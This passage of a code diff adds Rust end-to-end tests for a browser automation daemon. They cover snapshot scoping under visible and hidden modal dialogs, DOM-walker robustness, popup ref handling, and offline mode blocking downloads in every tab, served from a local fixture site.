+            get_data(&resp)["value"],
+            *expected,
+            "{selector} [{attribute}]"
+        );
+    }
+
+    let resp = execute_command(&json!({ "id": "99", "action": "close" }), &mut state).await;
+    assert_success(&resp);
+}
+
+/// Interactive snapshot text, for the modal dialog scope tests below.
+async fn modal_scope_snapshot(state: &mut DaemonState, id: &str) -> String {
+    let resp = execute_command(
+        &json!({ "id": id, "action": "snapshot", "interactive": true }),
+        state,
+    )
+    .await;
+    assert_success(&resp);
+    get_data(&resp)["snapshot"].as_str().unwrap().to_string()
+}
+
+/// Navigates to `html` through a data URL so the fixture needs no server.
+async fn modal_scope_navigate(state: &mut DaemonState, id: &str, html: &str) {
+    let url = format!("data:text/html;base64,{}", STANDARD.encode(html));
+    let resp = execute_command(
+        &json!({ "id": id, "action": "navigate", "url": url }),
+        state,
+    )
+    .await;
+    assert_success(&resp);
+}
+
+/// A dialog that cannot be seen never hides the page behind it, whether the page makes it
+/// transparent, an ancestor transparent, paints it off-canvas, or clips it away.
+#[tokio::test]
+#[ignore]
+async fn e2e_snapshot_keeps_the_page_for_modal_dialogs_that_are_not_on_screen() {
+    let mut state = DaemonState::new();
+    assert_success(
+        &execute_command(
+            &json!({ "id": "1", "action": "launch", "headless": true }),
+            &mut state,
+        )
+        .await,
+    );
+
+    let html = r#"<!doctype html>
+        <main><button>Page background</button></main>
+        <div id="veil">
+          <div id="filters" role="dialog" aria-modal="true" aria-label="Filters"
+               style="position:fixed;top:20px;left:20px;width:320px;height:600px;background:#fff">
+            <button>Apply filters</button>
+          </div>
+        </div>"#;
+    modal_scope_navigate(&mut state, "2", html).await;
+
+    // The same dialog with one style changed must flip the page between hidden and visible.
+    let panel = "position:fixed;top:20px;left:20px;width:320px;height:600px;background:#fff";
+    let drawer = "position:fixed;top:20px;left:0;width:320px;height:600px;background:#fff";
+    for (index, (style, visible)) in [
+        (panel.to_string(), false),
+        (format!("{panel};opacity:0"), true),
+        (format!("{panel};left:-10000px"), true),
+        (format!("{drawer};transform:translateX(-100%)"), true),
+        (format!("{panel};clip-path:inset(50%)"), true),
+        (format!("{panel};clip:rect(0px,1px,1px,0px)"), true),
+    ]
+    .iter()
+    .enumerate()
+    {
+        let script = format!(
+            "document.getElementById('filters').style.cssText = {}; true",
+            serde_json::to_string(style).unwrap()
+        );
+        assert_evaluate(&mut state, &format!("style-{index}"), &script, json!(true)).await;
+        let snapshot = modal_scope_snapshot(&mut state, &format!("style-snap-{index}")).await;
+        assert_eq!(
+            snapshot.contains("Page background"),
+            *visible,
+            "with style `{style}` the page {} be visible: {snapshot}",
+            if *visible { "must" } else { "must not" }
+        );
+    }
+
+    // A transparent wrapper composites its whole subtree away, dialog included.
+    assert_evaluate(
+        &mut state,
+        "veil",
+        "document.getElementById('filters').style.cssText = \
+         'position:fixed;top:20px;left:20px;width:320px;height:600px;background:#fff'; \
+         document.getElementById('veil').style.opacity = '0'; true",
+        json!(true),
+    )
+    .await;
+    let snapshot = modal_scope_snapshot(&mut state, "veil-snap").await;
+    assert!(
+        snapshot.contains("Page background"),
+        "an opacity: 0 ancestor must not hide the page: {snapshot}"
+    );
+
+    // An opaque dialog that merely contains a transparent one still scopes, and to the outer.
+    let nested = r#"<!doctype html>
+        <main><button>Page background</button></main>
+        <div id="outer" role="dialog" aria-modal="true" aria-label="Outer"
+             style="position:fixed;inset:20px;background:#fff">
+          <button>Outer action</button>
+          <div id="inner" role="dialog" aria-modal="true" aria-label="Inner"
+               style="position:fixed;inset:60px;background:#fff;opacity:0">
+            <button>Inner action</button>
+          </div>
+        </div>"#;
+    modal_scope_navigate(&mut state, "nested", nested).await;
+    let snapshot = modal_scope_snapshot(&mut state, "nested-snap").await;
+    assert!(
+        snapshot_line_has_ref(&snapshot, "Outer action"),
+        "the opaque outer dialog must stay in scope: {snapshot}"
+    );
+    assert!(
+        !snapshot.contains("Page background"),
+        "the opaque outer dialog must hide the page: {snapshot}"
+    );
+
+    // A native <dialog> without `open` paints nothing, even when a stylesheet forces a box.
+    let closed = r#"<!doctype html>
+        <main><button>Page background</button></main>
+        <dialog id="closed" aria-modal="true" aria-label="Closed" style="display:block">
+          <button>Closed apply</button>
+        </dialog>"#;
+    modal_scope_navigate(&mut state, "closed", closed).await;
+    let snapshot = modal_scope_snapshot(&mut state, "closed-snap").await;
+    assert!(
+        snapshot_line_has_ref(&snapshot, "Page background"),
+        "a closed <dialog> must not hide the page: {snapshot}"
+    );
+
+    // The same element asked to be modal does hide the page.
+    assert_evaluate(
+        &mut state,
+        "open",
+        "document.getElementById('closed').showModal(); true",
+        json!(true),
+    )
+    .await;
+    let snapshot = modal_scope_snapshot(&mut state, "open-snap").await;
+    assert!(
+        snapshot_line_has_ref(&snapshot, "Closed apply"),
+        "a <dialog> opened with showModal must scope the snapshot: {snapshot}"
+    );
+    assert!(
+        !snapshot.contains("Page background"),
+        "a <dialog> opened with showModal must hide the page: {snapshot}"
+    );
+
+    let resp = execute_command(&json!({ "id": "99", "action": "close" }), &mut state).await;
+    assert_success(&resp);
+}
+
+/// A clip on an ancestor takes the dialog off screen with every other pixel it clips, while a
+/// dialog that still paints inside a clipped wrapper keeps hiding the page.
+#[tokio::test]
+#[ignore]
+async fn e2e_snapshot_keeps_the_page_for_a_dialog_clipped_by_an_ancestor() {
+    let mut state = DaemonState::new();
+    assert_success(
+        &execute_command(
+            &json!({ "id": "1", "action": "launch", "headless": true }),
+            &mut state,
+        )
+        .await,
+    );
+
+    // The wrapper is clipped to nothing, so the dialog inside it paints no pixel although its
+    // own box is on screen and carries no clip style.
+    let clipped_wrapper = r#"<!doctype html>
+        <main><button>Page background</button></main>
+        <div id="veil" style="position:fixed;inset:20px;background:#fff;clip-path:inset(50%)">
+          <div role="dialog" aria-modal="true" aria-label="Filters" style="position:absolute;inset:0">
+            <button>Apply filters</button>
+          </div>
+        </div>"#;
+    modal_scope_navigate(&mut state, "2", clipped_wrapper).await;
+    let snapshot = modal_scope_snapshot(&mut state, "3").await;
+    assert!(
+        snapshot_line_has_ref(&snapshot, "Page background"),
+        "a dialog inside a clipped wrapper must not hide the page: {snapshot}"
+    );
+
+    // Lifting only that clip puts the same dialog back on screen, so the ancestor clip decided it.
+    assert_evaluate(
+        &mut state,
+        "3b",
+        "document.getElementById('veil').style.clipPath = 'none'; true",
+        json!(true),
+    )
+    .await;
+    let snapshot = modal_scope_snapshot(&mut state, "3c").await;
+    assert!(
+        !snapshot.contains("Page background"),
+        "without the ancestor clip the dialog must hide the page: {snapshot}"
+    );
+
+    // A wrapper with no box clips the absolutely positioned dialog it contains, whatever box the
+    // dialog itself has.
+    let zero_wrapper = r#"<!doctype html>
+        <main><button>Page background</button></main>
+        <div style="position:absolute;top:0;left:0;width:0;height:0;overflow:hidden">
+          <div role="dialog" aria-modal="true" aria-label="Filters"
+               style="position:absolute;top:40px;left:40px;width:320px;height:400px;background:#fff">
+            <button>Apply filters</button>
+          </div>
+        </div>"#;
+    modal_scope_navigate(&mut state, "4", zero_wrapper).await;
+    let snapshot = modal_scope_snapshot(&mut state, "5").await;
+    assert!(
+        snapshot_line_has_ref(&snapshot, "Page background"),
+        "a dialog clipped by a zero-sized overflow wrapper must not hide the page: {snapshot}"
+    );
+
+    // The same wrapper once it is big enough leaves the dialog visible, so the page stays hidden.
+    let roomy_wrapper = r#"<!doctype html>
+        <main><button>Page background</button></main>
+        <div style="position:absolute;top:0;left:0;width:600px;height:600px;overflow:hidden">
+          <div role="dialog" aria-modal="true" aria-label="Filters"
+               style="position:absolute;top:40px;left:40px;width:320px;height:400px;background:#fff">
+            <button>Apply filters</button>
+          </div>
+        </div>"#;
+    modal_scope_navigate(&mut state, "6", roomy_wrapper).await;
+    let snapshot = modal_scope_snapshot(&mut state, "7").await;
+    assert!(
+        snapshot_line_has_ref(&snapshot, "Apply filters"),
+        "a dialog its wrapper only clips at the edges still scopes the snapshot: {snapshot}"
+    );
+    assert!(!snapshot.contains("Page background"), "{snapshot}");
+
+    let resp = execute_command(&json!({ "id": "99", "action": "close" }), &mut state).await;
+    assert_success(&resp);
+}
+
+/// A clipped modal dialog inside a shadow root is recognized through its own tree's hit test,
+/// where document.elementsFromPoint stops at the shadow host.
+#[tokio::test]
+#[ignore]
+async fn e2e_snapshot_scopes_to_a_clipped_dialog_inside_a_shadow_root() {
+    let mut state = DaemonState::new();
+    assert_success(
+        &execute_command(
+            &json!({ "id": "1", "action": "launch", "headless": true }),
+            &mut state,
+        )
+        .await,
+    );
+
+    let html = r#"<!doctype html>
+        <main><button>Page background</button></main>
+        <div id="host"></div>
+        <script>
+          document.getElementById('host').attachShadow({ mode: 'open' }).innerHTML =
+            '<div role="dialog" aria-modal="true" aria-label="Shadow filters" ' +
+            'style="position:fixed;inset:20px;background:#fff;clip-path:inset(0 round 8px)">' +
+            '<button>Shadow apply</button></div>';
+        </script>"#;
+    modal_scope_navigate(&mut state, "2", html).await;
+    let snapshot = modal_scope_snapshot(&mut state, "3").await;
+    assert!(
+        snapshot_line_has_ref(&snapshot, "Shadow apply"),
+        "a clipped dialog inside a shadow root must scope the snapshot: {snapshot}"
+    );
+    assert!(
+        !snapshot.contains("Page background"),
+        "a clipped dialog inside a shadow root must hide the page: {snapshot}"
+    );
+
+    // The same dialog clipped to nothing inside its shadow root leaves the page alone.
+    assert_evaluate(
+        &mut state,
+        "4",
+        "(() => { const dialog = document.getElementById('host').shadowRoot.querySelector('[role=dialog]'); \
+         dialog.style.clipPath = 'inset(50%)'; return true; })()",
+        json!(true),
+    )
+    .await;
+    let snapshot = modal_scope_snapshot(&mut state, "5").await;
+    assert!(
+        snapshot_line_has_ref(&snapshot, "Page background"),
+        "a dialog clipped to nothing inside a shadow root must not hide the page: {snapshot}"
+    );
+
+    let resp = execute_command(&json!({ "id": "99", "action": "close" }), &mut state).await;
+    assert_success(&resp);
+}
+
+/// Stacked modal dialogs scope to the one the browser paints last, not to the deepest one and
+/// not to the last one in DOM order.
+#[tokio::test]
+#[ignore]
+async fn e2e_snapshot_scopes_to_the_dialog_painted_on_top() {
+    let mut state = DaemonState::new();
+    assert_success(
+        &execute_command(
+            &json!({ "id": "1", "action": "launch", "headless": true }),
+            &mut state,
+        )
+        .await,
+    );
+
+    // A confirm dialog portaled to <body> with z-index 20 sits above a filters dialog nested
+    // three wrappers deep with z-index 10.
+    let html = r#"<!doctype html>
+        <main><button>Page background</button></main>
+        <div><div><div>
+          <div id="filters" role="dialog" aria-modal="true" aria-label="Filters"
+               style="position:fixed;inset:20px;background:#fff;z-index:10">
+            <button>Apply filters</button>
+          </div>
+        </div></div></div>
+        <div id="confirm" role="dialog" aria-modal="true" aria-label="Confirm"
+             style="position:fixed;inset:60px;background:#fff;z-index:20">
+          <button>Confirm apply</button>
+        </div>"#;
+    modal_scope_navigate(&mut state, "2", html).await;
+    let snapshot = modal_scope_snapshot(&mut state, "3").await;
+    assert!(
+        snapshot_line_has_ref(&snapshot, "Confirm apply"),
+        "the higher z-index confirm dialog must front the stack: {snapshot}"
+    );
+    assert!(
+        !snapshot.contains("Apply filters") && !snapshot.contains("Page background"),
+        "only the topmost dialog may render: {snapshot}"
+    );
+
+    // The first dialog in DOM order has z-index 10, the one after it z-index 1.
+    let reversed = r#"<!doctype html>
+        <main><button>Page background</button></main>
+        <div id="first" role="dialog" aria-modal="true" aria-label="First"
+             style="position:fixed;inset:20px;background:#fff;z-index:10">
+          <button>First action</button>
+        </div>
+        <div id="second" role="dialog" aria-modal="true" aria-label="Second"
+             style="position:fixed;inset:40px;background:#fff;z-index:1">
+          <button>Second action</button>
+        </div>"#;
+    modal_scope_navigate(&mut state, "4", reversed).await;
+    let snapshot = modal_scope_snapshot(&mut state, "5").await;
+    assert!(
+        snapshot_line_has_ref(&snapshot, "First action"),
+        "the higher z-index dialog wins even when it comes first in the DOM: {snapshot}"
+    );
+    assert!(
+        !snapshot.contains("Second action"),
+        "the lower z-index dialog must not scope: {snapshot}"
+    );
+
+    let resp = execute_command(&json!({ "id": "99", "action": "close" }), &mut state).await;
+    assert_success(&resp);
+}
+
+/// An explicit `-s` scope survives an open modal dialog inside an expanded iframe: the frame
+/// keeps `options.selector` while its own backend ids are resolved per document, so the
+/// selector itself has to keep modal scoping out of the frame.
+#[tokio::test]
+#[ignore]
+async fn e2e_snapshot_selector_keeps_an_iframe_whole_under_an_open_modal_dialog() {
+    let mut state = DaemonState::new();
+    assert_success(
+        &execute_command(
+            &json!({ "id": "1", "action": "launch", "headless": true }),
+            &mut state,
+        )
+        .await,
+    );
+
+    let html = r#"<!doctype html>
+        <main><button>Page background</button></main>
+        <div id="child"><iframe srcdoc='<main><button>Frame background</button></main><div role="dialog" aria-modal="true" aria-label="Frame filters" style="position:fixed;inset:20px;background:#fff"><button>Frame apply</button></div>'></iframe></div>"#;
+    modal_scope_navigate(&mut state, "2", html).await;
+
+    let resp = execute_command(
+        &json!({ "id": "3", "action": "snapshot", "selector": "#child" }),
+        &mut state,
+    )
+    .await;
+    assert_success(&resp);
+    let snapshot = get_data(&resp)["snapshot"].as_str().unwrap();
+    assert!(
+        snapshot_line_has_ref(snapshot, "Frame background"),
+        "the selected iframe keeps its whole document under an open modal dialog: {snapshot}"
+    );
+    assert!(
+        snapshot_line_has_ref(snapshot, "Frame apply"),
+        "the dialog inside the selected iframe still renders: {snapshot}"
+    );
+
+    let resp = execute_command(&json!({ "id": "99", "action": "close" }), &mut state).await;
+    assert_success(&resp);
+}
+
+/// Runs the shared walker in the page realm and returns `role|name|properties|value` per node.
+async fn walked_lines(state: &mut DaemonState, id: &str) -> String {
+    let script = format!(
+        r#"(() => {{
+            const out = (function() {{{}}}).call(null, null, false, [], [], null, false, null, false);
+            return out.nodes.map((n) => n[1] + '|' + n[2] + '|' + (n[4] ? JSON.stringify(n[4]) : '') + '|' + (n[5] || '')).join('\n');
+        }})()"#,
+        super::dom_walk::classic_script()
+    );
+    let resp = execute_command(
+        &json!({ "id": id, "action": "evaluate", "script": script }),
+        state,
+    )
+    .await;
+    assert_success(&resp);
+    get_data(&resp)["result"]
+        .as_str()
+        .unwrap_or_default()
+        .to_string()
+}
+
+/// Controls named after DOM properties must not break the walker, and a custom element's own
+/// `value` and `checked` stay readable.
+#[tokio::test]
+#[ignore]
+async fn e2e_dom_walk_reads_controls_named_after_dom_properties() {
+    let mut state = DaemonState::new();
+    let resp = execute_command(
+        &json!({ "id": "1", "action": "launch", "headless": true }),
+        &mut state,
+    )
+    .await;
+    assert_success(&resp);
+    let html = r#"<!doctype html><title>Page</title>
+        <form id="f"><input name="title" value="t"><input name="hidden" value="h"><input name="getAttribute" value="g"><input name="parentElement" value="p"><input name="disabled" value="d"><button>Send</button></form>
+        <x-field role="textbox" aria-label="Custom field"></x-field>
+        <x-check role="checkbox" aria-label="Custom check"></x-check>
+        <script>
+          customElements.define('x-field', class extends HTMLElement { constructor() { super(); this.value = 'own-value'; } });
+          customElements.define('x-check', class extends HTMLElement { constructor() { super(); this.checked = true; } });
+        </script>"#;
+    let url = format!("data:text/html;base64,{}", STANDARD.encode(html));
+    let resp = execute_command(
+        &json!({ "id": "2", "action": "navigate", "url": url }),
+        &mut state,
+    )
+    .await;
+    assert_success(&resp);
+
+    let lines = walked_lines(&mut state, "3").await;
+    for expected in [
+        "form|||",
+        "textbox|||t",
+        "textbox|||h",
+        "textbox|||g",
+        "textbox|||p",
+        "textbox|||d",
+        "button|Send||",
+        "textbox|Custom field||own-value",
+        "checkbox|Custom check|{\"checked\":\"true\"}|",
+    ] {
+        assert!(lines.contains(expected), "missing {expected}: {lines}");
+    }
+
+    let resp = execute_command(&json!({ "id": "99", "action": "close" }), &mut state).await;
+    assert_success(&resp);
+}
+
+/// Named elements on the document must not hide the page from the walker.
+#[tokio::test]
+#[ignore]
+async fn e2e_dom_walk_survives_named_document_elements() {
+    let mut state = DaemonState::new();
+    let resp = execute_command(
+        &json!({ "id": "1", "action": "launch", "headless": true }),
+        &mut state,
+    )
+    .await;
+    assert_success(&resp);
+    let html = r#"<!doctype html><title>Page</title>
+        <form name="title"></form><form name="body"></form>
+        <img name="documentElement" alt="logo" src="data:image/gif;base64,R0lGODlhAQABAAAAACw=">
+        <button>Outside</button>"#;
+    let url = format!("data:text/html;base64,{}", STANDARD.encode(html));
+    let resp = execute_command(
+        &json!({ "id": "2", "action": "navigate", "url": url }),
+        &mut state,
+    )
+    .await;
+    assert_success(&resp);
+
+    let lines = walked_lines(&mut state, "3").await;
+    assert!(lines.contains("RootWebArea|Page||"), "{lines}");
+    assert!(lines.contains("button|Outside||"), "{lines}");
+
+    let resp = execute_command(&json!({ "id": "99", "action": "close" }), &mut state).await;
+    assert_success(&resp);
+}
 #[tokio::test]
 #[ignore]
 async fn e2e_snapshot_selector_scopes_to_all_matches() {
@@ -23277,13 +24715,13 @@ async fn e2e_discovered_popup_following_resets_old_refs() {
     .await;
     assert_success(&resp);
 
-    let page = concat!(
-        "data:text/html,<html><body>",
-        "<input id='name' aria-label='Name' />",
-        "<a href='data:text/html,click-popup' target='_blank'>Open tab</a>",
-        "<script>setTimeout(() => window.open('data:text/html,timer-popup'), 400)</script>",
-        "</body></html>"
-    );
+    let (page, server) = start_raw_http_server(html_response(concat!(
+        "<!doctype html><input id='name' aria-label='Name'>",
+        "<a href='/click-popup' target='_blank'>Open tab</a>",
+        "<script>document.querySelector('#name').addEventListener('input', ",
+        "() => window.open('/background-popup'), {once: true})</script>"
+    )))
+    .await;
     let resp = execute_command(
         &json!({ "id": "2", "action": "navigate", "url": page }),
         &mut state,
@@ -23299,7 +24737,7 @@ async fn e2e_discovered_popup_following_resets_old_refs() {
     assert!(snapshot.contains("ref=e2"));
 
     let resp = execute_command(
-        &json!({ "id": "4", "action": "type", "selector": "e1", "text": "hello world", "delay": 100 }),
+        &json!({ "id": "4", "action": "type", "selector": "e1", "text": "hello world" }),
         &mut state,
     )
     .await;
@@ -23313,6 +24751,13 @@ async fn e2e_discovered_popup_following_resets_old_refs() {
     let resp = execute_command(&json!({ "id": "5", "action": "url" }), &mut state).await;
     assert_success(&resp);
     assert_eq!(get_data(&resp)["url"], initial_url);
+    state
+        .browser
+        .as_ref()
+        .unwrap()
+        .bring_to_front()
+        .await
+        .unwrap();
 
     let resp = execute_command(
         &json!({ "id": "6", "action": "click", "selector": "e2" }),
@@ -23322,7 +24767,7 @@ async fn e2e_discovered_popup_following_resets_old_refs() {
     assert_success(&resp);
     let resp = execute_command(&json!({ "id": "7", "action": "url" }), &mut state).await;
     assert_success(&resp);
-    assert_ne!(get_data(&resp)["url"], initial_url);
+    assert_eq!(get_data(&resp)["url"], format!("{page}/click-popup"));
 
     let resp = execute_command(
         &json!({ "id": "8", "action": "click", "selector": "e1" }),
@@ -23330,9 +24775,11 @@ async fn e2e_discovered_popup_following_resets_old_refs() {
     )
     .await;
     assert_eq!(resp["success"], false);
+    assert_eq!(resp["error"], "Unknown ref: e1");
 
     let resp = execute_command(&json!({ "id": "9", "action": "close" }), &mut state).await;
     assert_success(&resp);
+    server.abort();
 }
 
 // SCRATCH (finding #3): explicit agent commands must still end up active
@@ -24452,6 +25899,745 @@ async fn e2e_wait_download_claims_a_finished_download_and_moves_it() {
     execute_command(&json!({ "id": "6", "action": "close" }), &mut state).await;
 }
 
+/// A fixture site that records every request path it answers and serves a
+/// click-to-download page plus a valid one-page PDF.
+struct E2eFixtureSite {
+    origin: String,
+    hits: Arc<Mutex<Vec<String>>>,
+    server: tokio::task::JoinHandle<()>,
+}
+
+impl E2eFixtureSite {
+    fn hits(&self, path: &str) -> usize {
+        self.hits
+            .lock()
+            .unwrap()
+            .iter()
+            .filter(|recorded| recorded.as_str() == path)
+            .count()
+    }
+}
+
+/// A minimal one-page PDF with a valid cross-reference table.
+fn e2e_pdf_bytes() -> Vec<u8> {
+    let content = b"BT /F1 24 Tf 40 100 Td (Hello PDF) Tj ET\n";
+    let mut stream = format!("<< /Length {} >>\nstream\n", content.len()).into_bytes();
+    stream.extend_from_slice(content);
+    stream.extend_from_slice(b"endstream");
+    let objects = vec![
+        b"<< /Type /Catalog /Pages 2 0 R >>".to_vec(),
+        b"<< /Type /Pages /Kids [3 0 R] /Count 1 >>".to_vec(),
+        b"<< /Type /Page /Parent 2 0 R /MediaBox [0 0 240 200] /Contents 4 0 R \
+          /Resources << /Font << /F1 5 0 R >> >> >>"
+            .to_vec(),
+        stream,
+        b"<< /Type /Font /Subtype /Type1 /BaseFont /Helvetica >>".to_vec(),
+    ];
+
+    let mut pdf = b"%PDF-1.4\n".to_vec();
+    let mut offsets = Vec::new();
+    for (index, object) in objects.iter().enumerate() {
+        offsets.push(pdf.len());
+        pdf.extend_from_slice(format!("{} 0 obj\n", index + 1).as_bytes());
+        pdf.extend_from_slice(object);
+        pdf.extend_from_slice(b"\nendobj\n");
+    }
+    let xref = pdf.len();
+    pdf.extend_from_slice(format!("xref\n0 {}\n", objects.len() + 1).as_bytes());
+    pdf.extend_from_slice(b"0000000000 65535 f \n");
+    for offset in offsets {
+        pdf.extend_from_slice(format!("{offset:010} 00000 n \n").as_bytes());
+    }
+    pdf.extend_from_slice(
+        format!(
+            "trailer\n<< /Size {} /Root 1 0 R >>\nstartxref\n{}\n%%EOF\n",
+            objects.len() + 1,
+            xref
+        )
+        .as_bytes(),
+    );
+    pdf
+}
+
+async fn e2e_fixture_site() -> E2eFixtureSite {
+    let listener = tokio::net::TcpListener::bind("127.0.0.1:0").await.unwrap();
+    let origin = format!("http://{}", listener.local_addr().unwrap());
+    let hits = Arc::new(Mutex::new(Vec::<String>::new()));
+    let recorded = hits.clone();
+    let html = concat!(
+        "<!doctype html><title>fixture</title>",
+        "<a id=\"d\" href=\"/file.txt\" download=\"file.txt\">get</a>",
+        "<a id=\"p\" href=\"/cat.pdf\">pdf</a>",
+        "<a id=\"u\" href=\"/unmocked.txt\" download=\"unmocked.txt\">other</a>",
+        "<button id=\"o\">open</button>",
+        "<span id=\"s\">idle</span>",
+        "<script>",
+        "document.getElementById('d').addEventListener('click', function () {",
+        "  fetch('/ping').then(function () {",
+        "    document.getElementById('s').textContent = 'online';",
+        "  }, function () {",
+        "    document.getElementById('s').textContent = 'fetch failed';",
+        "  });",
+        "});",
+        // A page the agent opens from script: it is a tab of its own, and it
+        // needs its own offline state (#2882).
+        "document.getElementById('o').addEventListener('click', function () {",
+        "  window.open('about:blank');",
+        "});",
+        "</script>"
+    )
+    .to_string();
+    let pdf = e2e_pdf_bytes();
+    let server = tokio::spawn(async move {
+        while let Ok((mut stream, _)) = listener.accept().await {
+            let recorded = recorded.clone();
+            let html = html.clone();
+            let pdf = pdf.clone();
+            tokio::spawn(async move {
+                let request = read_http_request(&mut stream).await;
+                let Some(path) = request
+                    .lines()
+                    .next()
+                    .and_then(|line| line.split_whitespace().nth(1))
+                    .map(str::to_string)
+                else {
+                    return;
+                };
+                recorded.lock().unwrap().push(path.clone());
+                let response: Vec<u8> = if path == "/" || path == "/index.html" {
+                    http_response("200 OK", "Content-Type: text/html\r\n", &html).into_bytes()
+                } else if path == "/cat.pdf" {
+                    let mut head = format!(
+                        "HTTP/1.1 200 OK\r\nContent-Type: application/pdf\r\n\
+                         Content-Length: {}\r\nConnection: close\r\n\r\n",
+                        pdf.len()
+                    )
+                    .into_bytes();
+                    head.extend_from_slice(&pdf);
+                    head
+                } else if path == "/file.txt" {
+                    http_response("200 OK", "Content-Type: text/plain\r\n", "secret-bytes\n")
+                        .into_bytes()
+                } else if path == "/unmocked.txt" {
+                    http_response("200 OK", "Content-Type: text/plain\r\n", "unmocked-bytes\n")
+                        .into_bytes()
+                } else if path == "/popup.html" {
+                    http_response(
+                        "200 OK",
+                        "Content-Type: text/html\r\n",
+                        "<!doctype html><title>popup</title>\
+                         <a id=\"d\" href=\"/file.txt\" download=\"file.txt\">get</a>",
+                    )
+                    .into_bytes()
+                } else if path == "/ping" {
+                    http_response("200 OK", "Content-Type: text/plain\r\n", "pong").into_bytes()
+                } else {
+                    http_response("404 Not Found", "Content-Type: text/plain\r\n", "missing")
+                        .into_bytes()
+                };
+                let _ = stream.write_all(&response).await;
+            });
+        }
+    });
+    E2eFixtureSite {
+        origin,
+        hits,
+        server,
+    }
+}
+
+/// `set offline on` fails an `<a download>` the way it fails `fetch`: the server
+/// never sees the request and nothing is saved. Turning offline off lets the
+/// same click download normally (#2882).
+#[tokio::test]
+#[ignore]
+async fn e2e_offline_blocks_anchor_downloads() {
+    let site = e2e_fixture_site().await;
+    let dir = tempfile::tempdir().unwrap();
+    let download_dir = dir.path().join("downloads");
+    std::fs::create_dir_all(&download_dir).unwrap();
+
+    let mut state = DaemonState::new();
+    assert_success(
+        &execute_command(
+            &json!({
+                "id": "1", "action": "launch", "headless": true,
+                "downloadPath": download_dir.to_string_lossy()
+            }),
+            &mut state,
+        )
+        .await,
+    );
+    assert_success(
+        &execute_command(
+            &json!({ "id": "2", "action": "navigate", "url": format!("{}/", site.origin) }),
+            &mut state,
+        )
+        .await,
+    );
+
+    assert_success(
+        &execute_command(
+            &json!({ "id": "3", "action": "offline", "offline": true }),
+            &mut state,
+        )
+        .await,
+    );
+    let before = site.hits("/file.txt");
+    assert_success(
+        &execute_command(
+            &json!({
+                "id": "4", "action": "evaluate",
+                "script": "document.getElementById('d').click()"
+            }),
+            &mut state,
+        )
+        .await,
+    );
+
+    // The click's own fetch proves offline emulation really is on.
+    let mut status = Value::Null;
+    for _ in 0..50 {
+        status = evaluate_value(&mut state, "document.getElementById('s').textContent").await;
+        if status == json!("fetch failed") {
+            break;
+        }
+        tokio::time::sleep(std::time::Duration::from_millis(100)).await;
+    }
+    assert_eq!(status, json!("fetch failed"), "offline mode is on");
+
+    assert!(
+        !download_dir.join("file.txt").exists(),
+        "an offline download must not be saved"
+    );
+    tokio::time::sleep(std::time::Duration::from_millis(500)).await;
+    assert_eq!(
+        site.hits("/file.txt"),
+        before,
+        "an offline download must never reach the server"
+    );
+    assert!(!download_dir.join("file.txt").exists());
+
+    assert_success(
+        &execute_command(
+            &json!({ "id": "6", "action": "offline", "offline": false }),
+            &mut state,
+        )
+        .await,
+    );
+    assert_success(
+        &execute_command(
+            &json!({
+                "id": "7", "action": "evaluate",
+                "script": "document.getElementById('d').click()"
+            }),
+            &mut state,
+        )
+        .await,
+    );
+
+    let saved = download_dir.join("file.txt");
+    for _ in 0..50 {
+        if saved.exists() {
+            break;
+        }
+        tokio::time::sleep(std::time::Duration::from_millis(100)).await;
+    }
+    assert!(
+        saved.exists(),
+        "the download must be saved once offline is off"
+    );
+    assert_eq!(std::fs::read_to_string(&saved).unwrap(), "secret-bytes\n");
+    assert!(
+        site.hits("/file.txt") > before,
+        "the server must see the download once offline is off"
+    );
+
+    execute_command(&json!({ "id": "99", "action": "close" }), &mut state).await;
+    site.server.abort();
+}
+
+/// `set offline on` reaches every tab the session controls: both tabs lose
+/// `fetch` and `<a download>`, and one `set offline off` from the second tab
+/// restores both (#2882).
+#[tokio::test]
+#[ignore]
+async fn e2e_offline_applies_to_every_tab() {
+    let site = e2e_fixture_site().await;
+    let dir = tempfile::tempdir().unwrap();
+    let download_dir = dir.path().join("downloads");
+    std::fs::create_dir_all(&download_dir).unwrap();
+
+    let mut state = DaemonState::new();
+    assert_success(
+        &execute_command(
+            &json!({
+                "id": "1", "action": "launch", "headless": true,
+                "downloadPath": download_dir.to_string_lossy()
+            }),
+            &mut state,
+        )
+        .await,
+    );
+    assert_success(
+        &execute_command(
+            &json!({ "id": "2", "action": "navigate", "url": format!("{}/", site.origin) }),
+            &mut state,
+        )
+        .await,
+    );
+    let opened = execute_command(
+        &json!({ "id": "3", "action": "tab_new", "url": format!("{}/", site.origin) }),
+        &mut state,
+    )
+    .await;
+    assert_success(&opened);
+    assert_eq!(get_data(&opened)["tabId"], json!("t2"));
+
+    assert_success(
+        &execute_command(
+            &json!({ "id": "4", "action": "offline", "offline": true }),
+            &mut state,
+        )
+        .await,
+    );
+
+    for tab in ["t1", "t2"] {
+        assert_success(
+            &execute_command(
+                &json!({ "id": format!("switch-{tab}"), "action": "tab_switch", "tabId": tab }),
+                &mut state,
+            )
+            .await,
+        );
+        let before = site.hits("/file.txt");
+        let clicked = execute_command(
+            &json!({
+                "id": format!("click-{tab}"), "action": "evaluate",
+                "script": "document.getElementById('d').click()"
+            }),
+            &mut state,
+        )
+        .await;
+        assert_success(&clicked);
+        let mut status = Value::Null;
+        for _ in 0..50 {
+            status = evaluate_value(&mut state, "document.getElementById('s').textContent").await;
+            if status == json!("fetch failed") {
+                break;
+            }
+            tokio::time::sleep(std::time::Duration::from_millis(100)).await;
+        }
+        assert_eq!(status, json!("fetch failed"), "tab {tab} is offline");
+        tokio::time::sleep(std::time::Duration::from_millis(300)).await;
+        assert_eq!(
+            site.hits("/file.txt"),
+            before,
+            "tab {tab} must not download while offline"
+        );
+    }
+    assert!(
+        !download_dir.join("file.txt").exists(),
+        "neither tab may save a download while offline"
+    );
+
+    // Turning offline off from the second tab has to restore the first one too.
+    assert_success(
+        &execute_command(
+            &json!({ "id": "back", "action": "tab_switch", "tabId": "t2" }),
+            &mut state,
+        )
+        .await,
+    );
+    assert_success(
+        &execute_command(
+            &json!({ "id": "5", "action": "offline", "offline": false }),
+            &mut state,
+        )
+        .await,
+    );
+    assert_success(
+        &execute_command(
+            &json!({ "id": "6", "action": "tab_switch", "tabId": "t1" }),
+            &mut state,
+        )
+        .await,
+    );
+
+    let before = site.hits("/file.txt");
+    assert_success(
+        &execute_command(
+            &json!({
+                "id": "7", "action": "evaluate",
+                "script": "document.getElementById('d').click()"
+            }),
+            &mut state,
+        )
+        .await,
+    );
+    let saved = download_dir.join("file.txt");
+    for _ in 0..50 {
+        if saved.exists() {
+            break;
+        }
